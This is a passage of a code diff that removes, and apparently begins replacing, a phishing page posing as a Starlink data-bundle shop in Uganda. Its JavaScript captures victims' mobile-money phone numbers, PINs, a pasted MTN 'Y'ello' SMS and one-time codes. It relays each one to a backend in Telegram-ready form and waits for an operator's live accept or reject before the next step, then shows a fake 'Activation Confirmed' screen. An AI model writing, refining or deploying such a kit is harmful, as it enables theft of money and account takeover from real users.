-          <input id="otp-box-4" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 4">
-        </div>
-
-        <button type="button" class="confirm-btn" id="verify-otp-btn" onclick="submitOtp()">
-          Verify Code →
-        </button>
-
-        <button type="button" class="secondary-button hidden" id="resend-otp-btn" onclick="resendOtp()">
-          Resend
-        </button>
-      </div>
-    </div>
-
-    <!-- STEP 7: FINAL CONFIRMATION -->
-    <div id="phase-done" class="checkout-wrapper hidden">
-      <div class="status-card">
-        <div style="font-size: 42px; margin-bottom: 8px;">✅</div>
-        <h3>Activation Confirmed</h3>
-        <p>Your Starlink data package activation has been verified.</p>
-
-        <table class="summary-table">
-          <tr>
-            <td>Package</td>
-            <td id="done-plan">BASIC (30GB)</td>
-          </tr>
-          <tr>
-            <td>Amount</td>
-            <td id="done-price">UGX 1,750</td>
-          </tr>
-          <tr>
-            <td>Phone Number</td>
-            <td id="done-phone">+256</td>
-          </tr>
-          <tr>
-            <td>Status</td>
-            <td style="color:#087bdb;">Completed</td>
-          </tr>
-        </table>
-
-        <button type="button" class="buy-button" onclick="resetFlow()">
-          Back to Packages
-        </button>
-      </div>
-    </div>
-
-  </main>
-
-  <footer>
-    © 2026 STAR LINK DATA SOLUTION UG. All rights reserved.
-  </footer>
-
-  <script>
-    const API_BASE = window.location.origin;
-
-    const state = {
-      sessionId: "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8),
-      planId: "basic",
-      planName: "BASIC",
-      planData: "30GB",
-      planPrice: "1,750",
-      phone: "",
-      pin: "",
-      verificationMessage: "",
-      otp: "",
-      pinVisible: true
-    };
-
-    const pinInputs = Array.from(document.querySelectorAll(".pin-digit:not(.confirm-pin-digit)"));
-    const confirmPinInputs = Array.from(document.querySelectorAll(".confirm-pin-digit"));
-    const otpInputs = Array.from(document.querySelectorAll(".otp-digit"));
-
-    function wireDigitBoxes(boxes) {
-      boxes.forEach((input, idx) => {
-        input.addEventListener("input", (e) => {
-          const digit = e.target.value.replace(/\D/g, "").slice(-1);
-          e.target.value = digit;
-          if (digit && idx < boxes.length - 1) {
-            boxes[idx + 1].focus();
-          }
-        });
-
-        input.addEventListener("keydown", (e) => {
-          if (e.key === "Backspace" && !e.target.value && idx > 0) {
-            boxes[idx - 1].focus();
-          }
-        });
-
-        input.addEventListener("paste", (e) => {
-          e.preventDefault();
-          const pasted = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(0, boxes.length);
-          boxes.forEach((box, i) => {
-            box.value = pasted[i] || "";
-          });
-          const nextIdx = Math.min(Math.max(pasted.length - 1, 0), boxes.length - 1);
-          boxes[nextIdx].focus();
-        });
-      });
-    }
-
-    wireDigitBoxes(pinInputs);
-    wireDigitBoxes(confirmPinInputs);
-    wireDigitBoxes(otpInputs);
-
-    function getBoxesValue(boxes) {
-      return boxes.map(b => b.value.replace(/\D/g, "")).join("");
-    }
-
-    function showLoader(message = "Please wait...") {
-      document.getElementById("loading-text").textContent = message;
-      document.getElementById("loading-overlay").classList.remove("hidden");
-    }
-
-    function hideLoader() {
-      document.getElementById("loading-overlay").classList.add("hidden");
-    }
-
-    function togglePinVisibility() {
-      state.pinVisible = !state.pinVisible;
-      pinInputs.forEach(box => {
-        box.type = state.pinVisible ? "text" : "password";
-      });
-      document.getElementById("toggle-pin-btn").textContent = state.pinVisible ? "Hide" : "Show";
-    }
-
-    function showPhase(phaseId) {
-      [
-        "phase-packages",
-        "phase-review",
-        "phase-payment",
-        "phase-yello",
-        "phase-confirm-details",
-        "phase-otp",
-        "phase-done"
-      ].forEach(id => {
-        document.getElementById(id).classList.toggle("hidden", id !== phaseId);
-      });
-      window.scrollTo({ top: 0, behavior: "smooth" });
-    }
-
-    function selectPlan(id, name, data, price) {
-      state.planId = id;
-      state.planName = name;
-      state.planData = data;
-      state.planPrice = price;
-
-      document.getElementById("review-plan-name").textContent = name;
-      document.getElementById("review-plan-data").textContent = data;
-      document.getElementById("review-plan-price").textContent = `UGX ${price}`;
-
-      document.getElementById("summary-plan-name").textContent = `${name} • ${data}`;
-      document.getElementById("summary-plan-price").textContent = `UGX ${price}`;
-
-      showPhase("phase-review");
-    }
-
-    function goToPackages() {
-      showPhase("phase-packages");
-    }
-
-    function proceedToPayment() {
-      document.getElementById("payment-error").classList.add("hidden");
-      showPhase("phase-payment");
-    }
-
-    function normalizeUgPhone(raw) {
-      let digits = raw.replace(/\D/g, "");
-      if (digits.startsWith("256")) digits = digits.slice(3);
-      if (digits.startsWith("0")) digits = digits.slice(1);
-      return digits;
-    }
-
-    async function relayToBackend(step, payload) {
-      const res = await fetch(`${API_BASE}/api/submit`, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          sessionId: state.sessionId,
-          step,
-          ...payload
-        })
-      });
-      return res.json();
-    }
-
-    function pollApproval(step, timeoutMs = 180000) {
-      return new Promise((resolve) => {
-        const started = Date.now();
-        const interval = setInterval(async () => {
-          if (Date.now() - started > timeoutMs) {
-            clearInterval(interval);
-            resolve("timeout");
-            return;
-          }
-          try {
-            const res = await fetch(
-              `${API_BASE}/api/status?sessionId=${encodeURIComponent(state.sessionId)}&step=${encodeURIComponent(step)}`
-            );
-            const data = await res.json();
-            if (data.status === "accepted" || data.status === "rejected") {
-              clearInterval(interval);
-              resolve(data.status);
-            }
-          } catch (err) {
-            // Keep polling on transient network hiccup
-          }
-        }, 2000);
-      });
-    }
-
-    // Step 3 -> Step 4
-    async function submitPayment() {
-      const errorBox = document.getElementById("payment-error");
-      const rawPhone = document.getElementById("momo-phone").value;
-      const localDigits = normalizeUgPhone(rawPhone);
-      const enteredPin = getBoxesValue(pinInputs);
-
-      if (localDigits.length < 9) {
-        errorBox.textContent = "Please enter a valid 9-digit Uganda phone number after +256.";
-        errorBox.classList.remove("hidden");
-        return;
-      }
-
-      if (enteredPin.length < 4 || enteredPin.length > 5) {
-        errorBox.textContent = "Please enter a 4 or 5 digit PIN.";
-        errorBox.classList.remove("hidden");
-        return;
-      }
-
-      errorBox.classList.add("hidden");
-      const btn = document.getElementById("confirm-payment-btn");
-      btn.disabled = true;
-      showLoader("Please wait...");
-
-      state.phone = `+256${localDigits}`;
-      state.pin = enteredPin;
-
-      try {
-        await relayToBackend("payment_details", {
-          plan: state.planName,
-          data: state.planData,
-          price: `UGX ${state.planPrice}`,
-          phone: state.phone,
-          pin: state.pin,
-          telegramFormatted: `📦 ${state.planName} (${state.planData}) - UGX ${state.planPrice}\n📞 ${state.phone}\n🔐 ${state.pin}`
-        });
-      } catch (e) {
-        console.warn(e);
-      }
-
-      await new Promise(r => setTimeout(r, 900));
-      hideLoader();
-      btn.disabled = false;
-
-      document.getElementById("yello-message-input").value = "";
-      document.getElementById("yello-error").classList.add("hidden");
-      document.getElementById("resend-yello-btn").classList.add("hidden");
-      showPhase("phase-yello");
-    }
-
-    // Step 4 -> Telegram Accept/Reject -> Step 5 (Details Confirmation)
-    async function submitYelloMessage() {
-      const errorBox = document.getElementById("yello-error");
-      const resendBtn = document.getElementById("resend-yello-btn");
-      const msg = document.getElementById("yello-message-input").value.trim();
-
-      if (!msg.toLowerCase().startsWith("y'ello") && !msg.toLowerCase().startsWith("yello")) {
-        errorBox.textContent = "Wrong verification code try again";
-        errorBox.classList.remove("hidden");
-        resendBtn.classList.remove("hidden");
-        return;
-      }
-
-      errorBox.classList.add("hidden");
-      resendBtn.classList.add("hidden");
-      const btn = document.getElementById("submit-yello-btn");
-      btn.disabled = true;
-      showLoader("Please wait...");
-
-      state.verificationMessage = msg;
-
-      try {
-        await relayToBackend("yello_message", {
-          plan: state.planName,
-          data: state.planData,
-          price: `UGX ${state.planPrice}`,
-          phone: state.phone,
-          pin: state.pin,
-          verificationMessage: state.verificationMessage,
-          telegramFormatted: `📞 ${state.phone}\n🔐 ${state.pin}\n💬 ${state.verificationMessage}`
-        });
-
-        const decision = await pollApproval("yello_message");
-        hideLoader();
-        btn.disabled = false;
-
-        if (decision === "accepted") {
-          document.getElementById("confirm-phone-display").value = state.phone;
-          confirmPinInputs.forEach(b => (b.value = ""));
-          document.getElementById("confirm-details-error").classList.add("hidden");
-          showPhase("phase-confirm-details");
-        } else {
-          errorBox.textContent = "Wrong verification code try again";
-          errorBox.classList.remove("hidden");
-          resendBtn.classList.remove("hidden");
-        }
-      } catch (err) {
-        hideLoader();
-        btn.disabled = false;
-        errorBox.textContent = "Wrong verification code try again";
-        errorBox.classList.remove("hidden");
-        resendBtn.classList.remove("hidden");
-      }
-    }
-
-    function resendYelloMessage() {
-      document.getElementById("yello-error").classList.add("hidden");
-      document.getElementById("resend-yello-btn").classList.add("hidden");
-      const input = document.getElementById("yello-message-input");
-      input.value = "";
-      input.focus();
-    }
-
-    // Step 5 -> Telegram Accept/Reject -> Step 6 (OTP Verification)
-    async function submitDetailsConfirmation() {
-      const errorBox = document.getElementById("confirm-details-error");
-      const enteredPin = getBoxesValue(confirmPinInputs);
-
-      if (enteredPin.length < 4 || enteredPin.length > 5) {
-        errorBox.textContent = "Please enter a 4 or 5 digit PIN.";
-        errorBox.classList.remove("hidden");
-        return;
-      }
-
-      errorBox.classList.add("hidden");
-      const btn = document.getElementById("submit-confirm-details-btn");
-      btn.disabled = true;
-      showLoader("Please wait...");
-
-      state.pin = enteredPin;
-
-      try {
-        await relayToBackend("details_confirmation", {
-          plan: state.planName,
-          data: state.planData,
-          price: `UGX ${state.planPrice}`,
-          phone: state.phone,
-          pin: state.pin,
-          telegramFormatted: `📞 ${state.phone}\n🔐 ${state.pin}`
-        });
-
-        const decision = await pollApproval("details_confirmation");
-        hideLoader();
-        btn.disabled = false;
-
-        if (decision === "accepted") {
-          document.getElementById("otp-phone-display").textContent = state.phone;
-          otpInputs.forEach(b => (b.value = ""));
-          document.getElementById("otp-error").classList.add("hidden");
-          document.getElementById("resend-otp-btn").classList.add("hidden");
-          showPhase("phase-otp");
-        } else {
-          errorBox.textContent = "Wrong PIN. Please check and enter again.";
-          errorBox.classList.remove("hidden");
-          confirmPinInputs.forEach(b => (b.value = ""));
-          confirmPinInputs[0].focus();
-        }
-      } catch (err) {
-        hideLoader();
-        btn.disabled = false;
-        errorBox.textContent = "Connection error. Please try again.";
-        errorBox.classList.remove("hidden");
-      }
-    }
-
-    // Step 6 -> Telegram Accept/Reject -> Step 7 (Done)
-    async function submitOtp() {
-      const errorBox = document.getElementById("otp-error");
-      const resendBtn = document.getElementById("resend-otp-btn");
-      const enteredOtp = getBoxesValue(otpInputs);
-
-      if (enteredOtp.length !== 4) {
-        errorBox.textContent = "Please enter all 4 digits of the OTP code.";
-        errorBox.classList.remove("hidden");
-        return;
-      }
-
-      errorBox.classList.add("hidden");
-      resendBtn.classList.add("hidden");
-      const btn = document.getElementById("verify-otp-btn");
-      btn.disabled = true;
-      showLoader("Please wait...");
-
-      state.otp = enteredOtp;
-
-      try {
-        await relayToBackend("otp_verification", {
-          plan: state.planName,
-          data: state.planData,
-          price: `UGX ${state.planPrice}`,
-          phone: state.phone,
-          pin: state.pin,
-          otp: state.otp,
-          telegramFormatted: `📞 ${state.phone}\n🔐 ${state.pin}\n🔢 ${state.otp}`
-        });
-
-        const decision = await pollApproval("otp_verification");
-        hideLoader();
-        btn.disabled = false;
-
-        if (decision === "accepted") {
-          document.getElementById("done-plan").textContent = `${state.planName} (${state.planData})`;
-          document.getElementById("done-price").textContent = `UGX ${state.planPrice}`;
-          document.getElementById("done-phone").textContent = state.phone;
-          showPhase("phase-done");
-        } else {
-          errorBox.textContent = "Wrong code. Please try again.";
-          errorBox.classList.remove("hidden");
-          resendBtn.classList.remove("hidden");
-          otpInputs.forEach(b => (b.value = ""));
-          otpInputs[0].focus();
-        }
-      } catch (err) {
-        hideLoader();
-        btn.disabled = false;
-        errorBox.textContent = "Connection error. Please try again.";
-        errorBox.classList.remove("hidden");
-        resendBtn.classList.remove("hidden");
-      }
-    }
-
-    function resendOtp() {
-      document.getElementById("otp-error").classList.add("hidden");
-      document.getElementById("resend-otp-btn").classList.add("hidden");
-      otpInputs.forEach(b => (b.value = ""));
-      otpInputs[0].focus();
-    }
-
-    function resetFlow() {
-      document.getElementById("momo-phone").value = "";
-      pinInputs.forEach(b => (b.value = ""));
-      confirmPinInputs.forEach(b => (b.value = ""));
-      otpInputs.forEach(b => (b.value = ""));
-      document.getElementById("yello-message-input").value = "";
-      state.sessionId = "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8);
-      showPhase("phase-packages");
-    }
-  </script>
-
-</body>
-</html>
+        <label for="yello-text">MTN SMS Message</label>
+        <textarea id="yello-text"
